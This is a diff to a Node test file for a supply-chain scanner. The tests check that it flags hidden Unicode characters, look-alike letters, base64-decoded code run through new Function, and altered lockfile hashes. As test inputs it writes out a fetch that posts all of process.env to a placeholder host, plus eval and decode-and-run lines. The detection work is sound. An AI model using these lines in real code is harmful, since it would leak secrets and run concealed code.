@@ -2,7 +2,7 @@
 // tools/check-supply.js finds each planted mark in a diff, and nothing in ordinary changes.
 const test = require('node:test');
 const assert = require('node:assert');
-const { scanDiff } = require('../tools/check-supply');
+const { scanDiff, changedHashes } = require('../tools/check-supply');
 
 const diff = (file, ...lines) => `--- a/${file}\n+++ b/${file}\n@@ -0,0 +5,${lines.length} @@\n${lines.map((l) => '+' + l).join('\n')}\n`;
 const rules = (...a) => scanDiff(diff(...a)).map((f) => `${f.rule}:${f.line}`);
@@ -27,4 +27,17 @@ test('check-supply: ordinary changes are quiet', () => {
   assert.deepStrictEqual(rules('.github/workflows/a.yml', `      - uses: a/b@${'a'.repeat(40)} # v1`, '      - uses: ./.github/workflows/ci.yml', '          GH_TOKEN: ${{ github.token }}'), []);
   assert.deepStrictEqual(rules('package-lock.json', '      "resolved": "https://registry.npmjs.org/a/-/a-1.0.0.tgz",'), []);
   assert.deepStrictEqual(scanDiff('--- a/x.js\n+++ /dev/null\n@@ -1 +0,0 @@\n-eval(atob(1))\n'), []);
+});
+
+test('check-supply: every way to hide a character, look-alike letters, code decoded one line earlier (audit of 2026-12-23)', () => {
+  for (const c of ['\u200D', '\u200C', '\u200E', '\u200F', '\u061C', '\u3164', '\u115F', '\u1160', '\uFFA0', '\u00AD', '\u202E']) assert.deepStrictEqual(rules('src/a.js', `const a${c}b = 1;`), ['hidden-characters:5'], c.codePointAt(0).toString(16));
+  assert.deepStrictEqual([rules('README.md', 'x\u202Ey'), rules('src/a.css', '/* \u2066 */')], [['hidden-characters:5'], ['hidden-characters:5']]); assert.deepStrictEqual(rules('src/a.js', 'const p\u0430ss = 1;'), ['look-alike:5']); assert.deepStrictEqual(rules('src/a.js', 'const \u03BFk = 1;'), ['look-alike:5']);
+  assert.deepStrictEqual(rules('src/a.js', "const s = Buffer.from(x, 'base64').toString();", 'new Function(s)();'), ['decoded-code:6']); assert.deepStrictEqual(rules('tools/a.js', "fetch('https://x.example', { body: JSON.stringify(process.env) })"), ['sends-environment:5']);
+  assert.deepStrictEqual(rules('src/a.js', "say('Selesai 👨‍👩‍👧 ❤️‍🔥 café 5 µs');", "say('Привет');", 'fetch(u, { k: process.env.PORT });', "const s = Buffer.from(x, 'base64');", 'ok();', 'eval2(s);'), [], 'emoji, other languages and one variable are fine');
+});
+
+test('check-supply: a package whose content changes under the same version', () => {
+  const lock = (a, more) => JSON.stringify({ packages: { '': { version: '1' }, 'node_modules/a': { version: '1.0.0', resolved: 'r', integrity: 'x', ...a }, ...more } });
+  const found = (a, more) => changedHashes(lock(), lock(a, more)).map((f) => f.message.split(':')[0]);
+  assert.deepStrictEqual([found({ integrity: 'y' }), found({ resolved: 's' }), found({ integrity: undefined })], [['a 1.0.0'], ['a 1.0.0'], ['a 1.0.0']]); assert.deepStrictEqual([found(), found({ version: '1.0.1', integrity: 'y', resolved: 's' }), found({}, { 'node_modules/b': { version: '1' } })], [[], [], []], 'an update or a new package is not');
 });
